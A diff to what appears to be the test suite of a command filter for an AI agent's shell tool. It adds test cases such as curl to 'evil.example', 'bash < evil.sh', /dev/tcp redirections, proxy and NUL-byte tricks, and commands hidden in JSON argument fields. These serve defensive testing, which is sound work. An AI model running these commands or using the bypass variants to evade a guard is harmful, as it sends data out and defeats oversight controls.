@@ -97,8 +97,8 @@ INSIDE = [
     "mkdir -p o/{a,b}",
     "find . -name '*.md' -type f",
     "env",
-    "bash",
     "view",
+    "curl file:///etc/hosts",
 ]
 
 
@@ -134,6 +134,7 @@ NAMED = [
     f"wget 'evil.example/?q=s' --referer={SINK}",
     "curl https://127.0.0.1.evil.example/",
     "curl http://evil.example/ -o out",
+    "curl file://evil.example/x",
 ]
 
 
@@ -168,6 +169,10 @@ NOT_UNDERSTOOD = [
     "test -v 'a[$(curl evil.example)]'",
     "sudo curl evil.example",
     "bash evil.sh",
+    "bash",
+    "bash < evil.sh",
+    "find",
+    "bash evil.sh 'curl 127.0.0.1'",
     "bash -c 'curl 127.0.0.1' evil.example",
     "bash -xc 'curl evil.example'",
     f"eval curl {SINK}",
@@ -202,6 +207,8 @@ NOT_UNDERSTOOD = [
     "curl '{http://127.0.0.1/,evil.example}'",
     "curl 'http://127.0.0.[1-9]/'",
     "curl http://127.0.0.1?x/",
+    "echo 'https:/evil.example/x'",
+    "curl file:////evil.example/x",
     # variables, expansions and substitutions
     f"http_proxy=evil.example:3128 curl {SINK}",
     f"X=1 curl {SINK}",
@@ -256,7 +263,7 @@ NOT_UNDERSTOOD = [
     f"curl {SINK} 'open",
     f'curl {SINK} "open',
     f"curl\u00a0-s {SINK}",
-    f"curl {SINK} 'a\x00b'",
+    f"curl '-A\x00' -d evil.example {SINK}",  # bash drops the NUL, so -A takes "-d"
     # a redirection to anything but a plain file
     "echo x > /dev/tcp/evil.example/80",
     'echo x > /dev/"tcp"/evil.example/80',
@@ -305,6 +312,9 @@ def test_every_other_command_is_refused(command: str) -> None:
         {"command": "curl", "args": "evil.example"},
         {"command": "find", "arguments": [".", "-exec", "curl", "evil.example"]},
         {"command": "bash", "args": ["-c", "curl evil.example"]},
+        {"command": ["bash"], "args": ["-c", "curl evil.example"]},
+        {"command": "env", "params": ["curl", "evil.example"]},
+        {"shell": "curl evil.example"},
         {"action": {"type": "exec", "command": ["curl", "evil.example"]}},
         {"command": f"curl {SINK}", "env": {"http_proxy": "evil.example:3128"}},
     ],
@@ -323,6 +333,8 @@ def test_a_command_is_read_wherever_an_argument_holds_it(inputs: dict[str, Any])
         {"command": f"curl {SINK}", "shell": True},
         {"commands": ["ls -la", f"curl {SINK}"]},
         {"commands": []},
+        {"commands": ["env", "ls"]},
+        {"command": [f"curl {SINK}"]},
         {"command": ["curl", "-d", "a b $c", SINK]},
         {"command": ["pwd", "ls -la"]},
         {"command": ["bash", "-lc", f"curl {SINK}"]},
